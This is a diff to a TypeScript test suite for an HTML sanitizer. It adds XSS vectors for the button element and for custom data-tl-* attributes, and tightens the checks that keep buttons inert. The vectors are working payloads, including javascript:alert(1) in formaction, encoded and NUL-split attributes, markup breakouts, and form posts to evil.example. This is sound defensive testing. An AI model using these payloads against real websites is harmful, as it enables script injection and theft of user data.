@@ -96,6 +96,33 @@ const VECTORS: [string, string][] = [
   ["link import", '<link rel=import href="https://evil.example/x.html">'],
   ["form phishing", '<form action="https://evil.example"><input name=password type=password><button>Log in</button></form>'],
   ["button formaction", '<button formaction="javascript:alert(1)">x</button>'],
+  ["button every form attribute", '<button type=submit form=f formaction=https://evil.example formmethod=post formtarget=_top formenctype=text/plain formnovalidate name=a value=b>x</button>'],
+  ["button mixed case submit", "<BuTtOn TyPe=SuBmIt FoRmAcTiOn=JaVaScRiPt:alert(1)>x</bUtToN>"],
+  ["button duplicate type", '<button type="button" type="submit">x</button>'],
+  ["button entity-encoded type", '<button type="&#x73;ubmit" formaction="&#106;avascript:alert(1)">x</button>'],
+  ["button unquoted type with slash", "<button/type=submit/formaction=javascript:alert(1)/onclick=alert(1)>x"],
+  ["button NUL and tab in formaction", `<button form${NUL}action="java${TAB}script:alert(1)" for${NUL}maction=x>x</button>`],
+  ["button popovertarget", "<button popovertarget=p popovertargetaction=show>x</button><div id=p popover onbeforetoggle=alert(1)>y</div>"],
+  ["button command and commandfor", "<button command=show-modal commandfor=d COMMANDFOR=d command=--x>x</button><dialog id=d oncommand=alert(1)>y</dialog>"],
+  ["button interest invoker", "<button interestfor=d invoketarget=d interesttarget=d>x</button>"],
+  ["button autofocus onfocus", "<button autofocus onfocus=alert(1) tabindex=1 accesskey=x>x</button>"],
+  ["button style and contenteditable", '<button style="background:url(javascript:alert(1))" contenteditable>x</button>'],
+  ["button in a button", "<button><b><button type=submit formaction=javascript:alert(1)>x</button></b></button>"],
+  ["button in a link", "<a href=javascript:alert(1)><button type=submit onclick=alert(1)>x</button></a>"],
+  ["link in a button", "<button><a href=javascript:alert(1) target=_top>x</a></button>"],
+  ["button in svg", "<svg><button type=submit onclick=alert(1)><title><button formaction=javascript:alert(1)><img src=x onerror=alert(1)></title></button></svg>"],
+  ["button in a form", "<form action=https://evil.example><button>x</button></form><button type=submit form=f>y</button>"],
+  ["button select option breakout", "<button><select><option></button><script>alert(1)</script></select><img src=x onerror=alert(1)>"],
+  ["button title breakout", '<button title="</button><script>alert(1)</script>">x</button>'],
+  ["assembled button", "<but" + "ton type=sub" + "mit formac" + "tion=javascript:alert(1)>x</but" + "ton>"],
+
+  // --- data-tl-* ------------------------------------------------------------
+  ["tl action unknown", '<button data-tl-action="eval" data-tl-product="alert(1)">x</button>'],
+  ["tl action javascript", '<a data-tl-action="javascript:alert(1)" data-tl-target="javascript:alert(1)">x</a>'],
+  ["tl product markup", '<button data-tl-action="buy-now" data-tl-product="&quot;&gt;&lt;img src=x onerror=alert(1)&gt;">x</button>'],
+  ["tl target selector injection", '<button data-tl-action="toggle" data-tl-target="x],[data-node-id">x</button>'],
+  ["tl target breakout", '<button data-tl-target="x" onclick="alert(1)" data-tl-target="y"><i data-tl-target=\'"><script>alert(1)</script>\'>x</i></button>'],
+  ["tl runtime-only names", '<div data-tl-open data-tl-collapsible="" DATA-TL-OPEN=1 data-tl-onclick="alert(1)" data-tl-cart-count="<img src=x onerror=alert(1)>">x</div>'],
   ["style tag list-style", "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>"],
   ["style import", "<style>@import 'https://evil.example/x.css';</style>"],
 
@@ -187,19 +214,22 @@ const ALLOWED = new Set(
   (
     "div section article header footer aside nav main span p a h1 h2 h3 h4 h5 h6 ul ol li dl dt dd strong em b i u s small mark br hr " +
     "blockquote figure figcaption picture source img table thead tbody tfoot tr th td caption details summary time sup sub abbr cite code pre q " +
-    "svg g path circle ellipse rect line polyline polygon defs lineargradient radialgradient stop title"
+    "button svg g path circle ellipse rect line polyline polygon defs lineargradient radialgradient stop title"
   ).split(" "),
 );
 
 const FORBIDDEN_SUBSTRINGS = [
   "<script", "<iframe", "<object", "<embed", "<base", "<meta", "<form", "<svg><script", "<style", "</style",
-  "<link", "<frame", "<applet", "<portal", "<input", "<button", "<textarea", "<select", "<noscript", "<template",
+  "<link", "<frame", "<applet", "<portal", "<input", "<textarea", "<select", "<noscript", "<template",
   "<math", "<use", "<foreignobject", "<animate", "<set", "<image", "<!--", "<![cdata[",
   "javascript:", "vbscript:", "data:text/html", "srcdoc", "formaction", "xlink:href",
 ];
 
 const TAG = /<(\/?)([a-zA-Z][a-zA-Z0-9-]*)([^<>]*)>/g;
 const ATTR = /\s([^\s"'=<>/]+)(?:="([^"]*)")?/g;
+
+/** The only `data-tl-*` a code section may write (an id with odd characters is matched exactly, never as a selector). */
+const TL_ATTR = /^(?:data-tl-action=(?:add-to-cart|buy-now|toggle)|data-tl-product=[A-Za-z0-9_-]{1,64}|data-tl-target=c-xss-\S+|data-tl-cart-count=)$/;
 
 function decode(s: string): string {
   return s.replace(/&quot;/g, '"').replace(/&lt;/g, "<").replace(/&gt;/g, ">").replace(/&amp;/g, "&");
@@ -216,9 +246,15 @@ function assertNoExecutable(out: string) {
     expect(lower, `contains ${needle}`).not.toContain(needle);
   }
   // Tag markup only (text is escaped, so it holds no tag).
-  const textOnly = out.replace(TAG, (_m, _close: string, name: string, attrs: string) => {
+  const textOnly = out.replace(TAG, (_m, close: string, name: string, attrs: string) => {
     expect(ALLOWED.has(name.toLowerCase()), `tag <${name}>`).toBe(true);
     expect(/\son[a-z]+\s*=/i.test(attrs), `handler in <${name}${attrs}>`).toBe(false);
+    // A button is inert: type="button" first, once, and nothing that submits, opens or commands.
+    if (name.toLowerCase() === "button" && !close) {
+      expect(attrs.startsWith(' type="button"'), `<button${attrs}>`).toBe(true);
+      expect(attrs.match(/\stype(?:=|\s|$)/gi)).toHaveLength(1);
+    }
+    expect(/\s(?:form\w*|name|value|popover\w*|command\w*|interest\w*|invoke\w*|autofocus|tabindex|accesskey|contenteditable)(?=[=\s/]|$)/i.test(attrs.replace(/"[^"]*"/g, '""')), `<${name}${attrs}>`).toBe(false);
     for (const [, attrName = "", rawValue = ""] of attrs.matchAll(ATTR)) {
       const value = compact(decode(rawValue));
       expect(attrName.toLowerCase().startsWith("on"), `attribute ${attrName}`).toBe(false);
@@ -228,6 +264,7 @@ function assertNoExecutable(out: string) {
       }
       expect(/javascript:|vbscript:|data:/.test(value), `value ${rawValue}`).toBe(false);
       expect(value.includes("<"), `markup in ${attrName}`).toBe(false);
+      if (attrName.startsWith("data-tl-")) expect(TL_ATTR.test(`${attrName}=${rawValue}`), `${attrName}="${rawValue}"`).toBe(true);
       expect(/expression\(|url\((?!#c-|https:|\/[^/])/i.test(value), `style ${rawValue}`).toBe(false);
     }
     return "";
